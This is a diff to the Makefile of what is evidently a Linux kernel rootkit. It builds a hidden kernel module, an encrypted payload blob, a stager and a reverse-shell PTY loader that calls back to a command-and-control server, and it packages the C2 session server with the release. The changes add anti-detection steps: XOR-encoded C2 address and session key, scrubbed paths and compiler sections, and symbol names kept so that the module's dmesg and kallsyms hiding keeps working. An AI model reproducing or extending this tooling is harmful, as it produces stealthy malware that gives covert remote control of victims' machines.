@@ -33,7 +33,7 @@ STAGER_SRC = $(NCH_DIR)/persist/stager.c
 CHACHA_SRC = $(NCH_DIR)/loader/chacha20.c
 CHACHA_TOOL_SRC = $(NCH_DIR)/loader/chacha_tool.c
 LOADER_SRC = $(NCH_DIR)/loader/loader.c
-BLOB_KEY_FILE = $(RELEASE_DIR)/.blob_key
+BLOB_KEY_FILE = $(NCH_DIR)/.blob_key
 
 # Kernel module build
 obj-m += $(MODULE_NAME).o
@@ -107,13 +107,21 @@ NCH_UNLOCK_HASH := $(shell python3 -c \
      print(hashlib.sha256(s+b'ul').hexdigest()[:8])" 2>/dev/null || echo "00000000")
 # NCH_UNLOCK_HASH is written into trigger_secret.h as a proper C string (not -D)
 # to avoid Kbuild quoting issues with ccflags-y string literals.
+# Session key for the loader's PTY relay: TRIGGER_SECRET padded/truncated to
+# 32 bytes, XOR-encoded so the secret is not a string literal in the binary.
+NCH_SESS_KEY_ENC := $(shell python3 -c \
+    "s=('$(TRIGGER_SECRET)'+'0'*32)[:32]; \
+     print('{'+','.join(str(ord(c)^0x5A) for c in s)+'}')" 2>/dev/null || echo '{0}')
 # F5: XOR-encode C2 IP — prevents IP from appearing in `strings dist/loader`.
 # Key derived from first byte of TRIGGER_SECRET so it varies per deploy.
 NCH_C2_XOR := $(shell python3 -c "print(ord('$(TRIGGER_SECRET)'[0]) & 0xFF)" 2>/dev/null || echo 42)
 NCH_C2_IP_ENC := $(shell python3 -c \
     "k=$(NCH_C2_XOR); ip='$(C2_IP)'; print('{'+','.join(str(ord(c)^k) for c in ip)+',0}')" \
     2>/dev/null || echo '{0}')
-DEFS += -DNCH_C2_XOR=$(NCH_C2_XOR) -DNCH_C2_IP_ENC='$(NCH_C2_IP_ENC)'
+# Length of C2_IP: the XOR encoding is not NUL-safe (a zero byte appears
+# whenever ip[0] == TRIGGER_SECRET[0]), so decode by length, not sentinel.
+NCH_C2_IP_LEN := $(shell python3 -c "print(len('$(C2_IP)'))" 2>/dev/null || echo 9)
+DEFS += -DNCH_C2_XOR=$(NCH_C2_XOR) -DNCH_C2_IP_ENC='$(NCH_C2_IP_ENC)' -DNCH_C2_IP_LEN=$(NCH_C2_IP_LEN)
 # F12: Derive ICMP magic ID from TRIGGER_SECRET: sha256(secret+"id")[:2] as uint16.
 # Used as the ICMP echo id field — replaces the fingerprintable seq range.
 NCH_ICMP_ID := $(shell python3 -c \
@@ -160,10 +168,11 @@ print('  int i;for(i=0;i<len;i++)dst[i]=_enc_trigger_secret[i]^NCH_TRIGGER_XOR_K
 print('  dst[len]=0;}'); \
 print('#endif'); \
 " > $@
-	@printf '#define YOUR_SRV_IP "%s"\n#define ICMP_MAGIC_SEQ %s\n' \
-		"$(C2_IP)" "$(ICMP_MAGIC_SEQ)" >> $@
+	@printf '#define ICMP_MAGIC_SEQ %s\n' "$(ICMP_MAGIC_SEQ)" >> $@
 	@printf '#define NCH_ICMP_ID %s\n' "$(NCH_ICMP_ID)" >> $@
-	@printf '#define NCH_UNLOCK_HASH "%s"\n' "$(NCH_UNLOCK_HASH)" >> $@
+	@printf '#define NCH_UNLOCK_HASH_ENC {' >> $@
+	@python3 -c "h='$(NCH_UNLOCK_HASH)'; print(','.join('0x%02x'%(ord(c)^0x5A) for c in h))" | tr -d '\n' >> $@
+	@printf '}\n#define NCH_UNLOCK_HASH_LEN 8\n' >> $@
 	@# v8.5 (critic T3): plaintext magic bytes hit `strings`/YARA directly.
 	@# Store XOR'd with the same rotating key as the secret; decode at init.
 	@printf '#define ICMP_MAGIC_PAYLOAD_ENC {' >> $@
@@ -202,7 +211,13 @@ release-precheck: $(TRIGGER_HDR)
 		fi; \
 	fi
 	@if [ "$(C2_IP)" = "127.0.0.1" ]; then \
-		echo "!! WARNING: C2_IP is 127.0.0.1 (trigger only valid from the host)"; \
+		if [ "$(RELEASE_ALLOW_DEFAULT)" = "1" ]; then \
+			echo "[precheck] C2_IP = 127.0.0.1 (allowed)"; \
+		else \
+			echo "!! ERROR: C2_IP is 127.0.0.1 — set a real C2 address."; \
+			echo "   Local lab builds: pass RELEASE_ALLOW_DEFAULT=1"; \
+			exit 1; \
+		fi; \
 	fi
 
 # Loader embedded as byte array: the module execs it from a memfd,
@@ -237,11 +252,27 @@ clean:
 
 # Cross-kernel release: build + package for a specific kernel
 # Usage: make release-kver TARGET_KVER=6.8.0-147-generic
-release-kver: clean $(TRIGGER_HDR) $(RELEASE_DIR)/loader $(LOADER_BLOB_HDR)
+# clean first, in its own sub-make: as a sibling prerequisite of the trigger
+# header it would delete the header after make already decided it was up to
+# date (parallel/ordered prerequisite race).
+release-kver:
+	+$(MAKE) clean
+	+$(MAKE) _release-kver
+
+_release-kver: $(TRIGGER_HDR) $(RELEASE_DIR)/loader $(LOADER_BLOB_HDR)
 	+$(MAKE) -C $(KDIR) M=$(NCH_DIR) modules ccflags-y="$(KMOD_CFLAGS)"
+	$(MAKE) release-strip
 	+$(MAKE) release-artifacts
 
+release-strip:
+	@if [ -f $(KO) ]; then \
+		strip --strip-unneeded $(KO) 2>/dev/null || strip --strip-debug $(KO); \
+		python3 $(NCH_DIR)/scripts/scrub_paths.py $(KO) $(NCH_DIR); \
+		objcopy --remove-section=.comment $(KO) 2>/dev/null || true; \
+	fi
+
 release-artifacts: $(RELEASE_DIR)/stager $(RELEASE_DIR)/chacha_tool $(RELEASE_DIR)/loader $(RELEASE_DIR)/blob.bin
+	@cp $(NCH_DIR)/server/c2_session.py $(RELEASE_DIR)/c2_session.py
 	@echo ""
 	@echo "=== RELEASE for kernel $(TARGET_KVER) ==="
 	@echo "Module:  $(MODULE_NAME).ko"
@@ -262,11 +293,13 @@ $(RELEASE_DIR)/stager: $(STAGER_SRC) $(CHACHA_SRC) $(BLOB_KEY_FILE) | $(RELEASE_
 	@KEY_ARRAY=$$(python3 -c "h=open('$(BLOB_KEY_FILE)').read().strip(); print('{'+','.join('0x'+h[i:i+2] for i in range(0,64,2))+'}')" ); \
 	gcc -std=c99 -Os "-DBLOB_KEY=$$KEY_ARRAY" -o $@ $(STAGER_SRC) $(CHACHA_SRC)
 	strip $@
+	objcopy --remove-section=.comment $@ 2>/dev/null || true
 
 # ---- ChaCha tool: encrypt/decrypt ----
 $(RELEASE_DIR)/chacha_tool: $(CHACHA_TOOL_SRC) $(CHACHA_SRC) | $(RELEASE_DIR)
 	gcc -std=c99 -O2 -o $@ $(CHACHA_TOOL_SRC) $(CHACHA_SRC)
 	strip $@
+	objcopy --remove-section=.comment $@ 2>/dev/null || true
 
 # ---- Loader: revshell PTY agent ----
 # -static only on <4.17 kernels (3.x/4.0-4.16) where dynamic linker startup
@@ -286,8 +319,9 @@ ifeq ($(_LUTIL),)
 _LUTIL := $(shell echo "void openpty(){}"|$(CC) -shared -o /dev/null -x c - -lutil 2>/dev/null && echo "-lutil" || echo "")
 endif
 $(RELEASE_DIR)/loader: $(LOADER_SRC) $(CHACHA_SRC) | $(RELEASE_DIR)
-	gcc -std=c99 -Os $(_LOADER_STATIC) -DNCH_C2_XOR=$(NCH_C2_XOR) -DNCH_C2_IP_ENC='$(NCH_C2_IP_ENC)' -DC2_PORT=$(C2_PORT) -o $@ $(LOADER_SRC) $(CHACHA_SRC) $(_LUTIL)
+	gcc -std=c99 -Os $(_LOADER_STATIC) -DNCH_C2_XOR=$(NCH_C2_XOR) -DNCH_C2_IP_ENC='$(NCH_C2_IP_ENC)' -DNCH_C2_IP_LEN=$(NCH_C2_IP_LEN) -DNCH_SESS_KEY_ENC='$(NCH_SESS_KEY_ENC)' -DNCH_SESS_KEY_LEN=$(TRIGGER_SECRET_LEN) -DC2_PORT=$(C2_PORT) -o $@ $(LOADER_SRC) $(CHACHA_SRC) $(_LUTIL)
 	strip $@
+	objcopy --remove-section=.comment $@ 2>/dev/null || true
 
 # ---- Encrypted blob from .ko (key-separated: nonce+ct only) ----
 $(RELEASE_DIR)/blob.bin: $(KO) $(RELEASE_DIR)/chacha_tool $(BLOB_KEY_FILE) | $(RELEASE_DIR)
@@ -296,9 +330,13 @@ $(RELEASE_DIR)/blob.bin: $(KO) $(RELEASE_DIR)/chacha_tool $(BLOB_KEY_FILE) | $(R
 # ---- Release: all artifacts in one command ----
 release: clean release-precheck
 	$(MAKE) all
-	@# Strip DWARF debug info from the .ko to remove source-path leaks
-	@# (strip --strip-debug preserves .symtab needed by finit_module)
-	@if [ -f $(KO) ]; then strip --strip-debug $(KO); fi
+	@# release-strip drops debug/unneeded locals, scrubs the absolute build
+	@# path, the compiler identification and the source paths embedded by
+	@# WARN sites, and removes .comment. Internal symbol names are kept on
+	@# purpose: the dmesg filter (clear_taint_dmesg.c) and the kallsyms
+	@# filter (selfdefense.c) match our frames by name, so renaming them
+	@# post-compile would silently disable that hiding.
+	$(MAKE) release-strip
 	$(MAKE) release-artifacts
 	@echo ""
 	@echo "=== RELEASE BUILD COMPLETE ==="
